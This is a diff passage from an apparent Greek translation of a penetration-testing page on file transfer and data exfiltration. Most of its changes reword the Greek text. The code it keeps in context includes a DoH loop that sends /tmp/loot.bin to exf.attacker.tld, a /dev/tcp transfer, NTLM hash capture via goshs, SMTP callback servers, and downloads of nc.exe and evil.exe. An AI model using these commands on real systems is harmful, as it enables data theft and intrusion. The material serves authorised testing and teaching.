+Το [goshs](https://github.com/patrickhener/goshs) είναι μια εναλλακτική λύση σε ένα μόνο δυαδικό αρχείο, η οποία παρέχει αρχεία μέσω SMB και καταγράφει κατακερματισμούς NTLM από πελάτες που συνδέονται.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -463,7 +475,7 @@ goshs
 
 ## SCP
 
-Ο επιτιθέμενος πρέπει να έχει το SSHd σε λειτουργία.
+Ο εισβολέας πρέπει να έχει εκτελούμενο το SSHd.
 
 ```bash
 scp <username>@<Attacker_IP>:<directory>/<filename>
@@ -471,7 +483,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-Εάν το θύμα έχει SSH, ο εισβολέας μπορεί να προσαρτήσει έναν κατάλογο από το θύμα στον υπολογιστή του εισβολέα.
+Αν το θύμα έχει SSH, ο εισβολέας μπορεί να προσαρτήσει έναν κατάλογο από το θύμα στον υπολογιστή του.
 
 ```bash
 sudo apt-get install sshfs
@@ -504,7 +516,7 @@ exec 6< /dev/tcp/10.10.10.10/4444
 cat <&6 > file.txt
 ```
 
-χάρη στον **@BinaryShadow\_**
+ευχαριστίες στο **@BinaryShadow\_**
 
 ## **ICMP**
 
@@ -528,7 +540,7 @@ sniff(iface="tun0", prn=process_packet)
 
 ## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS μέσω HTTPS (DoH)
 
-Αν το κλασικό DNS μέσω UDP/53 είναι θορυβώδες ή αποκλεισμένο, αλλά η εξερχόμενη κίνηση HTTPS επιτρέπεται σε μεγάλο βαθμό, το συνηθισμένο μοτίβο εξαγωγής δεδομένων μέσω ετικετών DNS μπορεί να ενσωματωθεί σε αιτήματα **DoH** προς έναν δημόσιο resolver. Διατηρήστε κάθε ετικέτα πολύ μικρότερη από το όριο των 63 byte του DNS και χρησιμοποιήστε ένα αλφάβητο ασφαλές για DNS, όπως το Base32.
+Αν η κλασική κίνηση DNS μέσω UDP/53 είναι θορυβώδης ή αποκλεισμένη, αλλά η εξερχόμενη κίνηση HTTPS επιτρέπεται γενικά, το συνηθισμένο μοτίβο εξαγωγής δεδομένων μέσω ετικετών DNS μπορεί να ενσωματωθεί σε αιτήματα **DoH** προς έναν δημόσιο επιλυτή. Κρατήστε κάθε ετικέτα αρκετά κάτω από το όριο των 63 byte του DNS και χρησιμοποιήστε ένα αλφάβητο ασφαλές για DNS, όπως το Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -541,13 +553,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-Στον authoritative DNS server για το `exf.attacker.tld`, ταξινομήστε τα queries με βάση το αριθμητικό πρόθεμα και ανασυνθέστε το Base32 stream. Έτσι, η μεταφορά παραμένει εντός του HTTPS προς τον resolver αντί να χρησιμοποιεί το κλασικό DNS μέσω UDP/53.<sup>[[2]](#references)</sup>
+Στον έγκυρο διακομιστή DNS για το `exf.attacker.tld`, ταξινομήστε τα ερωτήματα με βάση το αριθμητικό πρόθεμα και ανασυνθέστε τη ροή Base32. Έτσι, η μεταφορά παραμένει εντός HTTPS προς τον επιλυτή, αντί για το κλασικό DNS μέσω UDP/53.<sup>[[2]](#references)</sup>
 
-Για εργαλεία πλήρους αμφίδρομης σήραγγας DNS (`iodine`, `dnscat2` κ.λπ.), ανατρέξτε στη [σελίδα για τη διοχέτευση](tunneling-and-port-forwarding.md).
+Για εργαλεία αμφίδρομης διοχέτευσης DNS (`iodine`, `dnscat2` κ.λπ.), δείτε [τη σελίδα διοχέτευσης](tunneling-and-port-forwarding.md).
 
 ## **SMTP**
 
-Αν μπορείτε να στείλετε δεδομένα σε έναν SMTP server, μπορείτε να δημιουργήσετε έναν SMTP για να λαμβάνετε τα δεδομένα με python:
+Αν μπορείτε να στείλετε δεδομένα σε διακομιστή SMTP, μπορείτε να δημιουργήσετε έναν SMTP για να λάβετε τα δεδομένα με python:
 
 ```bash
 sudo python -m smtpd -n -c DebuggingServer :25
@@ -555,14 +567,14 @@ sudo python -m smtpd -n -c DebuggingServer :25
 
 ### goshs
 
-Το [goshs](https://github.com/patrickhener/goshs) μπορεί να θέσει γρήγορα σε λειτουργία έναν διακομιστή SMTP για να συλλαμβάνει email callbacks σε σενάρια εξαγωγής δεδομένων OOB.<sup>[[4]](#references)</sup>
+Το [goshs](https://github.com/patrickhener/goshs) μπορεί να θέσει γρήγορα σε λειτουργία έναν διακομιστή SMTP για να λαμβάνει απαντητικά email κατά τη διαρροή δεδομένων OOB.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMTP callback server
 goshs -smtp -smtp-domain [REDACTED]
 ```
 
-Τα email που λαμβάνονται και οι callbacks εμφανίζονται απευθείας στην έξοδο του τερματικού.
+Τα email και οι απαντήσεις που λαμβάνονται εμφανίζονται απευθείας στην έξοδο του τερματικού.
 Μπορεί να συνδυαστεί με τον διακομιστή callback DNS για πλήρη κάλυψη OOB:
 
 ```bash
@@ -572,7 +584,7 @@ goshs -dns -dns-ip 10.10.10.10 -smtp -smtp-domain [REDACTED]
 
 ## TFTP
 
-Από προεπιλογή στα XP και 2003 (σε άλλα πρέπει να προστεθεί ρητά κατά την εγκατάσταση)
+Από προεπιλογή στα XP και 2003 (στα υπόλοιπα πρέπει να προστεθεί ρητά κατά την εγκατάσταση)
 
 Στο Kali, **εκκινήστε τον διακομιστή TFTP**:
 
@@ -583,7 +595,7 @@ atftpd --daemon --port 69 /tftp
 cp /path/tp/nc.exe /tftp
 ```
 
-**Διακομιστής TFTP σε Python:**
+**Διακομιστής TFTP σε python:**
 
 ```bash
 pip install ptftpd
@@ -598,7 +610,7 @@ tftp -i <KALI-IP> get nc.exe
 
 ## PHP
 
-Κατεβάστε ένα αρχείο με μία εντολή PHP σε μία γραμμή:
+Κατεβάστε ένα αρχείο με ένα PHP one-liner:
 
 ```bash
 echo "<?php file_put_contents('nameOfFile', fopen('http://192.168.1.102/file', 'r')); ?>" > down2.php
@@ -646,7 +658,7 @@ cscript wget.vbs http://10.11.0.5/evil.exe evil.exe
 
 ## Debug.exe
 
-Το πρόγραμμα `debug.exe` όχι μόνο επιτρέπει την επιθεώρηση δυαδικών αρχείων, αλλά έχει επίσης τη **δυνατότητα να τα αναδημιουργεί από δεκαεξαδικά δεδομένα**. Αυτό σημαίνει ότι, παρέχοντας τα δεκαεξαδικά δεδομένα ενός δυαδικού αρχείου, το `debug.exe` μπορεί να δημιουργήσει το αρχείο. Ωστόσο, είναι σημαντικό να σημειωθεί ότι το debug.exe έχει **περιορισμό στη συναρμολόγηση αρχείων μεγέθους έως 64 kb**.<sup>[[1]](#references)</sup>
+Το πρόγραμμα `debug.exe` όχι μόνο επιτρέπει την επιθεώρηση δυαδικών αρχείων, αλλά έχει και τη **δυνατότητα ανακατασκευής τους από δεκαεξαδικά δεδομένα**. Αυτό σημαίνει ότι, παρέχοντας τα δεκαεξαδικά δεδομένα ενός δυαδικού αρχείου, το `debug.exe` μπορεί να δημιουργήσει το αρχείο. Ωστόσο, είναι σημαντικό να σημειωθεί ότι το debug.exe έχει **περιορισμό στη συναρμολόγηση αρχείων μεγέθους έως 64 KB**.<sup>[[1]](#references)</sup>
 
 ```bash
 # Reduce the size
@@ -659,19 +671,20 @@ wine exe2bat.exe nc.exe nc.txt
 ## <span class="translation-source-anchor" id="references"></span>Πηγές
 
 - [1] [Μεταφορά αρχείων στα Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
-- [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
+- [2] [Δημόσιο DNS της Google - DNS μέσω HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
 - [3] [Backend `crypt` του Rclone](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [Το Discord ως C2 και τα αποθηκευμένα στην cache στοιχεία που αφήνονται πίσω](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [5] [Το Discord ως C2 και τα ίχνη που αφήνουν πίσω τα αποθηκευμένα δεδομένα](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
 - [6] [Discord Webhooks – Εκτέλεση webhook](https://discord.com/developers/docs/resources/webhook#execute-webhook)
 - [7] [Discord Forensic Suite (αναλυτής cache)](https://github.com/jwdfir/discord_cache_parser)
 - [8] [Μεταφόρτωση αντικειμένων με προϋπογεγραμμένα URL - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Εκμετάλλευση της δυνατότητας Server Preferred Address του QUIC για την εκτέλεση επιθέσεων εξαγωγής δεδομένων](https://arxiv.org/abs/2505.05292)
-- [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
+- [9] [QUIC-Exfil: Εκμετάλλευση της λειτουργίας Server Preferred Address του QUIC για επιθέσεις εξαγωγής δεδομένων](https://arxiv.org/abs/2505.05292)
+- [10] [Τοποθέτηση blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Τεκμηρίωση του Rclone](https://rclone.org/docs/#configuration-encryption)
 - [12] [RubyHack – Έρευνα για τα RubyGems και RubyDoc](https://www.rubyhack.ai/)
-- [13] [Έρευνα ασφάλειας της JFrog – Ανάλυση του GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
-- [14] [API του RubyGems.org – Μέθοδοι gem και webhook](https://guides.rubygems.org/rubygems-org-api/)
-- [15] [Bitdefender – Το ransomware 3AM πλήττει ευρωπαϊκά σχολεία](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [13] [JFrog Security Research – Ανάλυση του GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [14] [API του RubyGems.org – μέθοδοι gem και webhook](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – Το 3AM πλήττει ευρωπαϊκά σχολεία](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+- [16] [Virus Bulletin - Gorbag: Orcs στα σύνορα (λευκή βίβλος)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag: Orcs στα σύνορα συλλέγουν πληροφορίες από την Ουκρανία](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Bot API του Telegram – αποστολή εγγράφου](https://core.telegram.org/bots/api#senddocument)
